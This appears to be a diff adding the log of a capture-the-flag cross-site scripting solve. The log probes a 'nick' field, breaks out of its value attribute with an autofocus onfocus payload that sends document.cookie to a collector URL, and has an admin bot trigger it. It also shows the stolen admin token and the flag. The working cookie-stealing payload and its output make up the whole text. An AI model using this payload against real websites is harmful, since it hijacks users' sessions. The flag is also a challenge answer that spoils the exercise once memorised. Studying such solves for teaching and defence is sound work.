@@ -1,0 +1,9 @@
+[*] Probe with a unique marker plus every special character
+    reflection: input name="nick" value="zq1&lt;&gt;"'`"></form></body></html>
+[*] Context = inside value="..."; < > encoded; " survives -> break out of the attribute
+    payload: " autofocus onfocus="fetch('http://localhost:5001/collect?c='+encodeURIComponent(document.cookie))" x="
+    rendered: <input name="nick" value="" autofocus onfocus="fetch('http://localhost:5001/collect?c='+encodeURIComponent(document.cookie))" x="">
+[*] Report the URL to the admin bot
+    bot: {'bot': 'visited'}
+    exfil: {'args': {'c': 'admin_token=FLAG{context_decides_the_payload}'}, 'body': '', 'path': '/collect?c=admin_token%3DFLAG%7Bcontext_decides_the_payload%7D'}
+[+] FLAG: FLAG{context_decides_the_payload}
